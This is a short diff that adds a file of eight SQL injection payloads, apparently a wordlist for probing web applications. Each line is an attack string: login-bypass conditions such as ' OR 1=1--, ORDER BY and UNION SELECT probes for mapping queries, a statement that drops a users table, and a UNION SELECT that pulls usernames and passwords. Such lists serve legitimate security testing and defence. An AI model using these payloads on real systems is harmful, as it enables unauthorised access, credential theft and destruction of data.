@@ -1,0 +1,8 @@
+' OR 1=1--
+" OR ""="
+1' ORDER BY 1--
+1' ORDER BY 100--
+1 UNION SELECT NULL--
+') OR ('1'='1
+'; DROP TABLE users--
+' UNION SELECT username,password FROM users--
